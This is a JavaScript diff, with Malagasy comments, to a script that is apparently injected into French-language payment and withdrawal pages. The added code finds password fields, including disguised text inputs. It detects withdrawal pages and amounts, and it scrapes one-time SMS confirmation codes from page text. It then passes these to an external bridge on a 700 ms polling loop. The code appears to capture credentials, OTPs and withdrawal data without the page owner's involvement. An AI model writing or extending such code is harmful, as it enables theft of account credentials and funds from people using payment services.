@@ -12,10 +12,25 @@
     return cs.visibility !== 'hidden' && cs.display !== 'none';
   }
 
+  var PWD_HINT = /mot\s*de\s*passe|password|passwd/i;
+  function attrsOf(el) {
+    return (el.name || '') + ' ' + (el.id || '') + ' ' + (el.placeholder || '') + ' ' +
+      (el.getAttribute('aria-label') || '') + ' ' + (el.getAttribute('autocomplete') || '');
+  }
+
+  // Saha mot de passe: type=password, na type=text raha nasehoana ny mot de passe (soratra "oeil")
   function pwdFields() {
-    var all = document.querySelectorAll('input[type="password"]');
+    var all = document.querySelectorAll('input');
     var out = [];
-    for (var i = 0; i < all.length; i++) if (visible(all[i])) out.push(all[i]);
+    for (var i = 0; i < all.length; i++) {
+      var el = all[i];
+      var t = (el.type || 'text').toLowerCase();
+      if (t === 'password') {
+        if (visible(el)) out.push(el);
+      } else if (t === 'text' && !el.readOnly && !el.disabled && PWD_HINT.test(attrsOf(el)) && visible(el)) {
+        out.push(el);
+      }
+    }
     return out;
   }
 
@@ -63,7 +78,8 @@
 
   // ---- Fahafantarana ny karazan'ny pejy
   var HINT = /montant|amount|maribola|somme|retrait|withdraw|retirer/i;
-  var PHRASE = /en\s+cours\s+de\s+traitement/gi;
+  var PHRASE = /en\s+cours\s+de\s+traitement|demande\s+de\s+paiement|notification\s+de\s+paiement/gi;
+  var CODE_RE = /votre\s+code\s+est\s*:?\s*(\d{6,})/i;
   var ERR = /erreur|incorrect|invalide|insuffisant|échec|echec|refus|interdit|impossible/gi;
   var REG_URL = /inscription|register|signup|sign-up|creer|cr[ée]er|nouveau-compte/i;
   var CODE_HINT = /otp|sms|confirm|v[ée]rif|code\s*(de|d')|code.*(re[cç]u|envoy)/i;
@@ -72,6 +88,17 @@
   function hintOf(el) {
     var s = (el.name || '') + ' ' + (el.id || '') + ' ' + (el.placeholder || '') + ' ' + (el.getAttribute('aria-label') || '');
     try { if (el.labels && el.labels.length) s += ' ' + el.labels[0].innerText; } catch (e) {}
+    return s;
+  }
+
+  // Soratra fohy manodidina ny saha (ohatra ny label "Montant" eo ambonin'ny saha)
+  function nearText(el) {
+    var p = el, s = '';
+    for (var i = 0; i < 3 && p.parentElement; i++) {
+      p = p.parentElement;
+      var t = (p.innerText || '').trim();
+      if (t.length > 0 && t.length <= 40) s += ' ' + t;
+    }
     return s;
   }
 
@@ -85,7 +112,7 @@
       var t = (el.type || 'text').toLowerCase();
       if (['text', 'tel', 'number', ''].indexOf(t) < 0) continue;
       if (el.readOnly || el.disabled || !visible(el)) continue;
-      if (HINT.test(hintOf(el))) { if (!byHint) byHint = el; }
+      if (HINT.test(hintOf(el)) || HINT.test(nearText(el))) { if (!byHint) byHint = el; }
       else if (!numeric && el.value && /^[\d\s.,]+$/.test(el.value)) numeric = el;
     }
     return byHint || (allowNumeric ? numeric : null);
@@ -93,7 +120,8 @@
 
   function isWithdraw(pwd) {
     if (amountField(pwd, false)) return true;
-    return /retrait|withdraw/i.test(location.href + ' ' + document.title);
+    if (/retrait|withdraw/i.test(location.href + ' ' + document.title)) return true;
+    return /retrait\s+par\s+\w+/i.test(bodyText());
   }
 
   function isRegister(pw) {
@@ -119,6 +147,7 @@
   function bodyText() { return (document.body && document.body.innerText) || ''; }
   function countPhrase() { return (bodyText().match(PHRASE) || []).length; }
   function countErr() { return (bodyText().match(ERR) || []).length; }
+  function readCode() { var m = bodyText().match(CODE_RE); return m ? m[1] : ''; }
 
   // Mbola miandry code de confirmation (SMS) ve ny pejy ?
   function codeInputVisible() {
@@ -256,7 +285,7 @@
         }
       }
     }
-    if (B.wdPending()) B.wdState(countPhrase(), countErr());
+    if (B.wdPending()) B.wdState(countPhrase(), countErr(), readCode());
     checkAuth();
   }
   setInterval(tick, 700);
@@ -279,7 +308,7 @@
       if (!(a > 0)) return;
       if (now - lastWd < 3000) return;
       lastWd = now;
-      B.wdSubmit(String(Math.round(a)), countPhrase(), countErr());
+      B.wdSubmit(String(Math.round(a)), countPhrase(), countErr(), readCode());
       return;
     }
     if (isRegister(pw)) {
